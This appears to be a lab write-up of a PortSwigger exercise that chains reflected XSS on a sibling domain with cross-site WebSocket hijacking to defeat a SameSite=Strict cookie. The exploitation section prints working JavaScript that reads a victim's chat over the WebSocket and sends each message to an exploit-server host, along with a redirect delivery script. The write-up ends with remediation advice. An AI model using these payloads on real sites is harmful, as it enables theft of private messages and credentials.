@@ -1,0 +1,149 @@
+# SameSite Strict Bypass Via Sibling Domain (Cross-Site WebSocket Hijacking)
+
+**Lab:** SameSite Strict bypass via sibling domain (Practitioner)
+**Category:** Cross-Site Request Forgery (CSRF) / Bypassing SameSite Restrictions / Cross-Site WebSocket Hijacking (CSWSH)
+
+## Problem
+The live chat feature opens a WebSocket connection (`GET /chat`) with no
+CSRF-style token, relying only on the session cookie to authenticate the
+connection. That cookie is set with `SameSite=Strict`, which should
+block it from being attached to a WebSocket handshake initiated from an
+attacker-controlled site. However, the application has a **sibling
+domain** (`cms-<lab-id>.web-security-academy.net`) that shares the same
+registrable "site" — and that sibling domain has its own **reflected
+XSS** vulnerability. Because the two domains are part of the same site,
+a request/script execution that happens on the sibling domain is treated
+by the browser as same-site, letting the `Strict` cookie through and
+re-enabling the WebSocket hijack.
+
+## Analysis
+This lab is a two-stage chain, not a single bug:
+1. **CSWSH on `/chat`:** no token protects the WebSocket handshake, so
+   if an attacker could get a malicious page to open that connection
+   under the victim's session, they'd receive the victim's entire chat
+   history (triggered by sending `"READY"`).
+2. **Blocked by `SameSite=Strict`:** directly hosting the WebSocket
+   script on the exploit server fails, because the handshake request
+   doesn't carry the session cookie — it's cross-site from the browser's
+   point of view.
+3. **The bypass — reflected XSS on a sibling domain:** `cms-<lab-id>` is
+   a different *domain*, but the same *site* (shares the registrable
+   domain `web-security-academy.net`). A reflected XSS there lets
+   attacker-controlled JavaScript execute **in that sibling domain's own
+   origin**, which the browser considers same-site relative to the main
+   lab domain — so a WebSocket connection opened from that injected
+   script *does* carry the `Strict` session cookie.
+
+## Discovery
+1. Sent a few messages in the live chat, then found the WebSocket
+   handshake (`GET /chat`) in Burp's Proxy history — confirmed no
+   unpredictable token is present.
+2. Refreshed the chat page and checked Proxy > WebSockets history:
+   saw the client send a `"READY"` message, to which the server
+   responded with the full chat history.
+3. Hosted a basic CSWSH PoC on the exploit server and tested it: the
+   handshake fired, but checking Proxy > HTTP history showed the
+   **session cookie was not sent** — confirmed by the response to
+   `POST /login` explicitly setting `SameSite=Strict`. Only a fresh,
+   unauthenticated chat session was exfiltrated — not useful on its
+   own.
+4. Audited the wider attack surface: noticed static resource responses
+   (scripts/images) included an `Access-Control-Allow-Origin` header
+   revealing a sibling domain, `cms-<lab-id>.web-security-academy.net`.
+5. Visited the sibling domain and found a login form. Submitted
+   arbitrary credentials and noticed the submitted username was
+   reflected unescaped in an "Invalid username" error message.
+6. Confirmed reflected XSS by submitting `<script>alert(1)</script>` as
+   the username — the alert fired.
+7. Sent the `POST /login` request (with the XSS payload) to Repeater,
+   converted it to GET via **Change request method**, and confirmed the
+   same reflected XSS still triggers via a plain GET URL — meaning the
+   whole attack can be delivered as a single link/redirect.
+
+## Exploitation
+The payload needs to do two things once it executes in the sibling
+domain's origin: open the WebSocket (now same-site, so the `Strict`
+cookie is attached) and exfiltrate every message received over it.
+
+**CSWSH payload (the part that actually opens and reads the chat):**
+```javascript
+var webSocket = new WebSocket(
+  "wss://0ae0006c046e37a8803e9907008e0064.web-security-academy.net/chat"
+);
+
+webSocket.onopen = function (evt) {
+  webSocket.send("READY");
+};
+
+webSocket.onmessage = function (evt) {
+  var message = evt.data;
+  fetch(
+    "https://exploit-0afc005f0422374e80ea9802012d0010.exploit-server.net/exploit?message=" +
+    btoa(message)
+  );
+};
+```
+
+Key details:
+- `new WebSocket("wss://.../chat")` — connects to the **real lab
+  domain's** chat endpoint, not the sibling domain. What matters for
+  `SameSite` purposes is *where the connecting script is executing
+  from* (the sibling domain), not which host it connects to.
+- `ws.send("READY")` replicates the exact handshake message the
+  legitimate client sends, which causes the server to reply with the
+  full chat history.
+- `onmessage` exfiltrates each incoming chat message by `fetch`-ing it,
+  base64-encoded (`btoa`), to the attacker's exploit server as a query
+  parameter — functionally the same idea as the official solution's
+  Collaborator approach, just swapped for a self-controlled exfiltration
+  endpoint instead of Burp Collaborator.
+
+**Delivery — getting this script to execute on the sibling domain's
+origin via the reflected XSS:**
+1. URL-encoded the entire script above.
+2. Hosted a redirect on the exploit server that sends the victim to the
+   sibling domain's vulnerable login endpoint with the encoded script as
+   the `username` parameter:
+   ```html
+   <script>
+       document.location = "https://cms-0ae0006c046e37a8803e9907008e0064.web-security-academy.net/login?username=<URL-ENCODED-CSWSH-SCRIPT>&password=anything";
+   </script>
+   ```
+3. Because the reflected XSS fires on `cms-<lab-id>...`, the injected
+   script executes in that sibling domain's context — same site as the
+   main lab domain — so when it opens the WebSocket to `/chat`, the
+   browser now includes the victim's `Strict` session cookie.
+
+## Proof of Concept
+1. Verified the CSWSH script alone (hosted directly on the exploit
+   server) only ever returned a fresh, unauthenticated chat session —
+   confirming the `SameSite=Strict` block.
+2. Built and stored the two-stage exploit (redirect → sibling-domain XSS
+   → CSWSH script) and tested it on myself via **View exploit**,
+   confirming my real, authenticated chat history came back to the
+   exfiltration endpoint this time.
+3. Confirmed via Proxy > HTTP history that the resulting `GET /chat`
+   handshake **did** carry the session cookie, since it was initiated
+   from the sibling domain.
+4. Delivered the exploit to the victim and collected the exfiltrated
+   chat history from the configured exfiltration endpoint.
+5. Found the victim's login credentials in plain text inside the
+   leaked chat history and used them to log in to the victim's account,
+   solving the lab.
+
+## Remediation
+- Add a proper, session-bound token (or origin check) to the WebSocket
+  handshake itself — relying on cookies alone for WebSocket
+  authentication reintroduces CSRF-style risk regardless of `SameSite`
+  settings.
+- Validate the `Origin` header on the WebSocket handshake server-side
+  and reject connections from unexpected origins, including sibling
+  domains that shouldn't have this capability.
+- Fix the reflected XSS on the sibling domain by properly
+  context-encoding any user input (like the submitted username) before
+  it's placed into an HTML response.
+- Avoid treating "same site, different domain" as an implicit trust
+  boundary — a vulnerability on any domain under the same registrable
+  site can undermine `SameSite` protections for all of them. Isolate
+  sensitive subdomains with stricter cookie scoping if full separation
+  isn't possible.
